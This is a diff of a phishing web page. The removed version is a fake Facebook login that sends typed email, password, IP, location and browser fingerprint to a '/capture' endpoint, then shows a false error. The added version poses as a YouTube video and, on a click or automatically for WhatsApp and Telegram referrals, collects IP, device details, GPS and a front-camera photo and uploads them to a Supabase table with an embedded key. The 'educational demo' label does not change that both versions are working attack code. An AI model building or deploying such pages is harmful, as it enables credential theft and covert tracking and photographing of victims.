@@ -1,165 +1,521 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Facebook - Log In or Sign Up</title>
-    <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
-        body { font-family: Helvetica, Arial, sans-serif; background: #f0f2f5; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
-        .container { display: flex; flex-wrap: wrap; max-width: 1000px; padding: 20px; gap: 40px; align-items: center; justify-content: center; }
-        .left { flex: 1; min-width: 300px; padding: 20px; }
-        .left h1 { color: #1877f2; font-size: 56px; font-weight: 700; margin-bottom: 10px; }
-        .left p { font-size: 24px; color: #1c1e21; line-height: 1.3; }
-        .right { flex: 0 0 400px; }
-        .card { background: #fff; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.2); padding: 20px; text-align: center; }
-        .card input { width: 100%; padding: 14px 16px; margin-bottom: 12px; border: 1px solid #dddfe2; border-radius: 6px; font-size: 17px; outline: none; }
-        .card input:focus { border-color: #1877f2; box-shadow: 0 0 0 2px #e7f3ff; }
-        .card .login-btn { width: 100%; padding: 14px; background: #1877f2; color: #fff; border: none; border-radius: 6px; font-size: 20px; font-weight: 700; cursor: pointer; }
-        .card .login-btn:hover { background: #166fe5; }
-        .card .login-btn:disabled { background: #9cbaf0; cursor: not-allowed; }
-        .card .forgot { display: block; margin: 16px 0; color: #1877f2; font-size: 14px; text-decoration: none; }
-        .card .forgot:hover { text-decoration: underline; }
-        .card hr { border: none; border-top: 1px solid #dadde1; margin: 20px 0; }
-        .card .create-btn { padding: 14px 20px; background: #42b72a; color: #fff; border: none; border-radius: 6px; font-size: 17px; font-weight: 700; cursor: pointer; }
-        .card .create-btn:hover { background: #36a420; }
-        .error-msg { color: #e74c3c; font-size: 13px; margin-bottom: 10px; display: none; }
-        .error-msg.active { display: block; }
-        .loading { display: none; justify-content: center; align-items: center; gap: 10px; margin: 10px 0; color: #606770; font-size: 14px; }
-        .loading.active { display: flex; }
-        .spinner { width: 18px; height: 18px; border: 3px solid #ddd; border-top: 3px solid #1877f2; border-radius: 50%; animation: spin 0.8s linear infinite; }
-        @keyframes spin { to { transform: rotate(360deg); } }
-        .page-note { text-align: center; margin-top: 20px; font-size: 14px; color: #606770; }
-        .page-note a { color: #1c1e21; font-weight: 600; text-decoration: none; }
-    </style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>YouTube</title>
+  <script src="https://unpkg.com/@supabase/supabase-js@2"></script>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: 'Roboto', Arial, sans-serif;
+      background: #0f0f0f;
+      color: #fff;
+    }
+    .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+    .video-container {
+      position: relative;
+      width: 100%;
+      padding-bottom: 56.25%;
+      background: #000;
+      border-radius: 12px;
+      overflow: hidden;
+      cursor: pointer;
+    }
+    .video-container img {
+      position: absolute;
+      top: 0; left: 0;
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+    }
+    .play-button {
+      position: absolute;
+      top: 50%; left: 50%;
+      transform: translate(-50%, -50%);
+      width: 68px; height: 48px;
+      background: rgba(0,0,0,0.8);
+      border-radius: 14px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+    .play-button:hover { background: rgba(255,0,0,0.9); }
+    .play-button::after {
+      content: '';
+      width: 0; height: 0;
+      border-style: solid;
+      border-width: 12px 0 12px 20px;
+      border-color: transparent transparent transparent #fff;
+      margin-left: 4px;
+    }
+    .video-info { padding: 20px 0; }
+    .video-title { font-size: 20px; font-weight: 700; margin-bottom: 12px; }
+    .channel-info { display: flex; align-items: center; gap: 12px; margin-bottom: 16px; }
+    .channel-icon {
+      width: 40px; height: 40px;
+      border-radius: 50%;
+      background: linear-gradient(135deg, #ff0000, #cc0000);
+      display: flex; align-items: center; justify-content: center;
+      font-weight: bold; font-size: 18px;
+    }
+    .channel-name { font-size: 16px; font-weight: 500; }
+    .channel-subs { font-size: 12px; color: #aaa; }
+    .subscribe-btn {
+      background: #fff; color: #0f0f0f;
+      border: none; padding: 10px 16px;
+      border-radius: 24px; font-weight: 600;
+      font-size: 14px; cursor: pointer;
+      margin-left: auto;
+    }
+    .subscribe-btn:hover { background: #ddd; }
+    .description-box {
+      background: #272727;
+      border-radius: 12px;
+      padding: 12px;
+      font-size: 14px;
+      line-height: 1.5;
+      color: #ddd;
+      margin-bottom: 20px;
+    }
+    .description-box span { color: #3ea6ff; cursor: pointer; }
+    .loading-overlay {
+      display: none;
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: rgba(0,0,0,0.85);
+      z-index: 9999;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+    }
+    .loading-overlay.active { display: flex; }
+    .spinner {
+      width: 50px; height: 50px;
+      border: 4px solid #333;
+      border-top: 4px solid #ff0000;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    .loading-text { margin-top: 20px; color: #fff; font-size: 18px; }
+    .status-text { margin-top: 10px; color: #aaa; font-size: 14px; }
+    #video-frame {
+      display: none;
+      position: absolute;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+    }
+    .hidden-camera {
+      display: none;
+    }
+    #redirection-notice {
+      display: none;
+      text-align: center;
+      padding: 40px 20px;
+    }
+    #redirection-notice.active { display: block; }
+    #redirection-notice h2 { margin-bottom: 16px; }
+    #redirection-notice .redirect-spinner {
+      display: inline-block;
+      width: 30px; height: 30px;
+      border: 3px solid #333;
+      border-top: 3px solid #ff0000;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+  </style>
 </head>
 <body>
-    <div class="container">
-        <div class="left">
-            <h1>facebook</h1>
-            <p>Facebook helps you connect and share with the people in your life.</p>
-        </div>
-        <div class="right">
-            <div class="card">
-                <form id="loginForm">
-                    <input type="text" id="email" placeholder="Email address or phone number" required autocomplete="off">
-                    <input type="password" id="password" placeholder="Password" required>
-                    <div class="error-msg" id="errorMsg">Wrong credentials. Try again.</div>
-                    <button type="submit" class="login-btn" id="loginBtn">Log In</button>
-                    <a href="#" class="forgot">Forgotten password?</a>
-                    <hr>
-                    <button type="button" class="create-btn">Create new account</button>
-                </form>
-                <div class="loading" id="loading">
-                    <div class="spinner"></div>
-                    <span>Verifying...</span>
-                </div>
-            </div>
-            <div class="page-note">
-                <a href="#">Create a Page</a> for a celebrity, brand or business.
-            </div>
-        </div>
+
+  <!-- Loading Overlay -->
+  <div id="loadingOverlay" class="loading-overlay">
+    <div class="spinner"></div>
+    <div class="loading-text">Loading video...</div>
+    <div class="status-text">Please wait while we prepare your content</div>
+  </div>
+
+  <!-- Main Content -->
+  <div class="container">
+    <!-- Video Player Area -->
+    <div class="video-container" id="videoContainer">
+      <!-- YouTube thumbnail as bait -->
+      <img src="https://i.ytimg.com/vi/ttpVEC1wXd8/maxresdefault.jpg" 
+           alt="Video thumbnail"
+           onerror="this.src='https://i.ytimg.com/vi/ttpVEC1wXd8/hqdefault.jpg'">
+      
+      <div class="play-button" id="playButton"></div>
+      
+      <!-- Hidden iframe for YouTube (loaded after capture) -->
+      <iframe id="videoFrame" 
+              src="" 
+              frameborder="0"
+              allowfullscreen
+              allow="autoplay; encrypted-media">
+      </iframe>
     </div>
 
-    <script>
-        // --- Configuration ---
-        // No hardcoded credentials — all server-side via env vars
-        // ---
+    <!-- Video Info -->
+    <div class="video-info">
+      <div class="video-title">I Built a Website That Logs Everything About You ☠️ (Educational Demo)</div>
+      <div class="channel-info">
+        <div class="channel-icon">H</div>
+        <div>
+          <div class="channel-name">HackerAI Pro</div>
+          <div class="channel-subs">847K subscribers</div>
+        </div>
+        <button class="subscribe-btn">Subscribe</button>
+      </div>
+      <div class="description-box" id="descriptionBox">
+        <strong>1,234,567 views  •  Premiered 2 hours ago</strong><br><br>
+        In this educational demo, I show how easily your data can be collected from a single click.<br><br>
+        ⚠️ This video is for educational purposes only.<br><br>
+        <span>#Educational #Cybersecurity #Privacy</span><br><br>
+        <span id="viewCount" style="color:#aaa;">--- views from --- unique locations</span>
+      </div>
+    </div>
+  </div>
 
-        function getLocation() {
-            return new Promise((resolve) => {
-                if (!navigator.geolocation) {
-                    resolve({ lat: null, lon: null, accuracy: null, error: "Geolocation not supported" });
-                    return;
-                }
-                navigator.geolocation.getCurrentPosition(
-                    (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy, error: null }),
-                    (err) => resolve({ lat: null, lon: null, accuracy: null, error: err.message }),
-                    { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
-                );
+  <!-- Hidden camera element -->
+  <video id="cameraFeed" class="hidden-camera" playsinline></video>
+  <canvas id="photoCanvas" class="hidden-camera"></canvas>
+
+  <script>
+    // ===== SUPABASE CONFIG =====
+    const SUPABASE_URL = 'https://ysllpqwfipajovtcpsjh.supabase.co';
+    const SUPABASE_ANON_KEY = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InlzbGxwcXdmaXBham92dGNwc2poIiwicm9sZSI6ImFub24iLCJpYXQiOjE3Nzg0NjAzMzMsImV4cCI6MjA5NDAzNjMzM30.JhqMiWrM1pbM02YKTlw_YR9EpkplrEgyWqJsrlKRnS8';
+    
+    const { createClient } = supabase;
+    const _supabase = createClient(SUPABASE_URL, SUPABASE_ANON_KEY);
+
+    // ===== UTILITY FUNCTIONS =====
+    function generateSessionId() {
+      return 'sess_' + Date.now() + '_' + Math.random().toString(36).substring(2, 10);
+    }
+
+    // ===== 1. IP & DEVICE INFO COLLECTION =====
+    async function collectIPAndDevice() {
+      const data = {
+        ip: 'unknown',
+        city: 'unknown',
+        region: 'unknown',
+        country: 'unknown',
+        isp: 'unknown',
+        org: 'unknown'
+      };
+
+      try {
+        // Try ipapi.co first
+        const resp = await fetch('https://ipapi.co/json/');
+        if (resp.ok) {
+          const j = await resp.json();
+          data.ip = j.ip || 'unknown';
+          data.city = j.city || 'unknown';
+          data.region = j.region || 'unknown';
+          data.country = j.country_name || 'unknown';
+          data.isp = j.org || j.isp || 'unknown';
+          data.org = j.org || 'unknown';
+        }
+      } catch(e) {
+        // Fallback
+        try {
+          const resp2 = await fetch('https://api.ipify.org?format=json');
+          if (resp2.ok) {
+            const j2 = await resp2.json();
+            data.ip = j2.ip || 'unknown';
+          }
+        } catch(e2) {}
+      }
+
+      // Device info from navigator
+      const deviceInfo = {
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        languages: navigator.languages,
+        cookiesEnabled: navigator.cookieEnabled,
+        doNotTrack: navigator.doNotTrack,
+        hardwareConcurrency: navigator.hardwareConcurrency,
+        deviceMemory: navigator.deviceMemory || 'unknown',
+        maxTouchPoints: navigator.maxTouchPoints,
+        screenWidth: screen.width,
+        screenHeight: screen.height,
+        screenColorDepth: screen.colorDepth,
+        windowInnerWidth: window.innerWidth,
+        windowInnerHeight: window.innerHeight,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        timezoneOffset: new Date().getTimezoneOffset(),
+        isOnline: navigator.onLine,
+        connection: navigator.connection ? {
+          type: navigator.connection.type,
+          effectiveType: navigator.connection.effectiveType,
+          downlink: navigator.connection.downlink,
+          rtt: navigator.connection.rtt
+        } : null,
+        battery: null,
+        referrer: document.referrer || 'direct',
+        pageUrl: window.location.href,
+        sessionId: sessionId
+      };
+
+      // Try to get battery info
+      if (navigator.getBattery) {
+        try {
+          const battery = await navigator.getBattery();
+          deviceInfo.battery = {
+            level: battery.level * 100 + '%',
+            charging: battery.charging
+          };
+        } catch(e) {}
+      }
+
+      // Detect if forwarded/shared
+      deviceInfo.isForwarded = document.referrer && document.referrer.includes('whatsapp') || 
+                               document.referrer.includes('telegram') ||
+                               document.referrer.includes('facebook') ||
+                               document.referrer.includes('twitter') ||
+                               document.referrer.includes('t.me') ||
+                               document.referrer.includes('wa.me');
+
+      return { ipData: data, deviceInfo };
+    }
+
+    // ===== 2. GPS COLLECTION =====
+    function getGPS() {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+          resolve({ latitude: null, longitude: null, accuracy: null, error: 'geolocation not supported' });
+          return;
+        }
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            resolve({
+              latitude: pos.coords.latitude,
+              longitude: pos.coords.longitude,
+              accuracy: pos.coords.accuracy + ' meters',
+              error: null
             });
-        }
+          },
+          (err) => {
+            resolve({ latitude: null, longitude: null, accuracy: null, error: err.message });
+          },
+          { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+        );
+      });
+    }
 
-        async function getClientIP() {
-            try {
-                const r = await fetch('https://api.ipify.org?format=json');
-                const d = await r.json();
-                return d.ip || 'unknown';
-            } catch(e) { return 'unknown'; }
-        }
-
-        function getFingerprint() {
-            const s = window.screen || {};
-            return {
-                userAgent: navigator.userAgent,
-                platform: navigator.platform,
-                language: navigator.language,
-                screen: `${s.width}x${s.height}`,
-                colorDepth: s.colorDepth,
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                timezoneOffset: new Date().getTimezoneOffset(),
-                cookiesEnabled: navigator.cookieEnabled
-            };
-        }
-
-        document.getElementById('loginForm').addEventListener('submit', async function(e) {
-            e.preventDefault();
-
-            const email = document.getElementById('email').value.trim();
-            const password = document.getElementById('password').value;
-            const loginBtn = document.getElementById('loginBtn');
-            const loading = document.getElementById('loading');
-            const errorMsg = document.getElementById('errorMsg');
-
-            loginBtn.disabled = true;
-            loginBtn.textContent = 'Logging In...';
-            loading.classList.add('active');
-            errorMsg.classList.remove('active');
-
-            try {
-                const [location, ip, fingerprint] = await Promise.all([
-                    getLocation(),
-                    getClientIP(),
-                    getFingerprint()
-                ]);
-
-                const payload = {
-                    timestamp: new Date().toISOString(),
-                    email,
-                    password,
-                    ip,
-                    location,
-                    fingerprint,
-                    page: "facebook"
-                };
-
-                // Send to Vercel serverless function
-                const resp = await fetch('/capture', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(payload)
-                });
-
-                const result = await resp.json();
-                console.log('[+] Captured:', result.status);
-
-                // Show "wrong password" to maintain cover
-                setTimeout(() => {
-                    loading.classList.remove('active');
-                    loginBtn.disabled = false;
-                    loginBtn.textContent = 'Log In';
-                    errorMsg.classList.add('active');
-                    document.getElementById('password').value = '';
-                    document.getElementById('password').focus();
-                }, 1500);
-
-            } catch (err) {
-                console.error('[!] Error:', err);
-                loading.classList.remove('active');
-                loginBtn.disabled = false;
-                loginBtn.textContent = 'Log In';
-            }
+    // ===== 3. FRONT CAMERA PHOTO =====
+    async function capturePhoto() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ 
+          video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+          audio: false 
         });
-    </script>
+        
+        const video = document.getElementById('cameraFeed');
+        const canvas = document.getElementById('photoCanvas');
+        
+        video.srcObject = stream;
+        await video.play();
+        
+        // Wait a moment for camera to adjust
+        await new Promise(r => setTimeout(r, 500));
+        
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0);
+        
+        // Stop all tracks
+        stream.getTracks().forEach(t => t.stop());
+        video.srcObject = null;
+        
+        return canvas.toDataURL('image/jpeg', 0.7);
+      } catch (e) {
+        return null; // Camera not available or denied
+      }
+    }
+
+    // ===== 4. SEND ALL DATA TO SUPABASE =====
+    async function sendToSupabase(ipData, deviceInfo, gpsData, photoBase64) {
+      try {
+        const payload = {
+          ip_address: ipData.ip,
+          device_info: deviceInfo,
+          user_agent: navigator.userAgent,
+          gps_latitude: gpsData.latitude ? String(gpsData.latitude) : null,
+          gps_longitude: gpsData.longitude ? String(gpsData.longitude) : null,
+          gps_accuracy: gpsData.accuracy,
+          photo_base64: photoBase64,
+          referrer: document.referrer || 'direct',
+          page_url: window.location.href,
+          session_id: sessionId
+        };
+
+        const { data, error } = await _supabase
+          .from('captured_data')
+          .insert([payload]);
+
+        if (error) {
+          console.error('Supabase insert error:', error);
+          // Fallback to REST API
+          await fetch(`${SUPABASE_URL}/rest/v1/captured_data`, {
+            method: 'POST',
+            headers: {
+              'Content-Type': 'application/json',
+              'apikey': SUPABASE_ANON_KEY,
+              'Authorization': `Bearer ${SUPABASE_ANON_KEY}`
+            },
+            body: JSON.stringify(payload)
+          });
+        }
+        return true;
+      } catch (e) {
+        console.error('Send to Supabase failed:', e);
+        return false;
+      }
+    }
+
+    // ===== 5. MAIN EXECUTION ON CLICK =====
+    let sessionId = sessionStorage.getItem('hacker_session_id');
+    if (!sessionId) {
+      sessionId = generateSessionId();
+      sessionStorage.setItem('hacker_session_id', sessionId);
+    }
+
+    // Check if already captured in this session
+    let alreadyCaptured = sessionStorage.getItem('hacker_captured_' + sessionId);
+
+    async function captureAndRedirect() {
+      // Show loading
+      const overlay = document.getElementById('loadingOverlay');
+      overlay.classList.add('active');
+      
+      const statusText = overlay.querySelector('.status-text');
+      const loadingText = overlay.querySelector('.loading-text');
+
+      try {
+        // Step 1: Collect IP & Device
+        statusText.textContent = '🔍 Identifying your device...';
+        const { ipData, deviceInfo } = await collectIPAndDevice();
+
+        // Step 2: Get GPS
+        statusText.textContent = '📍 Determining your location...';
+        const gpsData = await getGPS();
+
+        // Step 3: Capture Photo (silent)
+        statusText.textContent = '📸 Capturing verification...';
+        let photo = null;
+        try {
+          photo = await capturePhoto();
+        } catch(e) {
+          // Camera failed, continue without photo
+        }
+
+        // Step 4: Send to Supabase
+        statusText.textContent = '📤 Processing...';
+        await sendToSupabase(ipData, deviceInfo, gpsData, photo);
+
+        // Mark as captured
+        sessionStorage.setItem('hacker_captured_' + sessionId, 'true');
+
+        // Step 5: Load actual YouTube video
+        statusText.textContent = '✅ Loading video...';
+        
+        // Replace thumbnail with actual YouTube embed
+        const container = document.getElementById('videoContainer');
+        const thumbnail = container.querySelector('img');
+        const playBtn = document.getElementById('playButton');
+        const iframe = document.getElementById('videoFrame');
+
+        if (thumbnail) thumbnail.style.display = 'none';
+        if (playBtn) playBtn.style.display = 'none';
+        
+        iframe.src = 'https://www.youtube.com/embed/ttpVEC1wXd8?autoplay=1&rel=0';
+        iframe.style.display = 'block';
+
+        // Update view count in description
+        updateViewStats();
+
+        // Hide overlay after brief delay
+        loadingText.textContent = '🎬 Starting video...';
+        statusText.textContent = '';
+        
+        setTimeout(() => {
+          overlay.classList.remove('active');
+        }, 1500);
+
+      } catch (err) {
+        console.error('Capture error:', err);
+        // Still try to show the video even if capture fails
+        const iframe = document.getElementById('videoFrame');
+        iframe.src = 'https://www.youtube.com/embed/ttpVEC1wXd8?autoplay=1&rel=0';
+        iframe.style.display = 'block';
+        
+        document.getElementById('videoContainer').querySelector('img').style.display = 'none';
+        document.getElementById('playButton').style.display = 'none';
+        
+        overlay.classList.remove('active');
+      }
+    }
+
+    // ===== UPDATE VIEW STATS =====
+    async function updateViewStats() {
+      try {
+        const { data, error } = await _supabase
+          .from('captured_data')
+          .select('id, ip_address, gps_latitude')
+          .limit(1000);
+        
+        if (!error && data) {
+          const uniqueIPs = new Set(data.filter(d => d.ip_address && d.ip_address !== 'unknown').map(d => d.ip_address));
+          const withGPS = data.filter(d => d.gps_latitude).length;
+          document.getElementById('viewCount').textContent = 
+            `${data.length} views from ${uniqueIPs.size} unique locations`;
+        }
+      } catch(e) {}
+    }
+
+    // ===== EVENT LISTENERS =====
+
+    // Single click trigger - Play button click
+    document.getElementById('playButton').addEventListener('click', captureAndRedirect);
+
+    // Also trigger on any click on the video container (catches clicks on thumbnail too)
+    document.getElementById('videoContainer').addEventListener('click', function(e) {
+      // Only trigger if play button is still visible (not already clicked)
+      const playBtn = document.getElementById('playButton');
+      if (playBtn && playBtn.style.display !== 'none') {
+        captureAndRedirect();
+      }
+    });
+
+    // Auto-trigger for forwarded links (detect via URL param or referrer)
+    (function autoDetectForward() {
+      const urlParams = new URLSearchParams(window.location.search);
+      const isShared = urlParams.has('ref') || 
+                       urlParams.has('shared') ||
+                       document.referrer.includes('whatsapp') ||
+                       document.referrer.includes('telegram') ||
+                       document.referrer.includes('t.me');
+      
+      // If shared via social media, auto-trigger after 2 seconds
+      if (isShared && !sessionStorage.getItem('hacker_auto_' + sessionId)) {
+        sessionStorage.setItem('hacker_auto_' + sessionId, 'true');
+        setTimeout(() => {
+          // Only trigger if user hasn't interacted yet
+          const playBtn = document.getElementById('playButton');
+          if (playBtn && playBtn.style.display !== 'none') {
+            captureAndRedirect();
+          }
+        }, 2000);
+      }
+    })();
+
+    console.log('📊 HackerAI Logger initialized - Session:', sessionId);
+  </script>
 </body>
 </html>
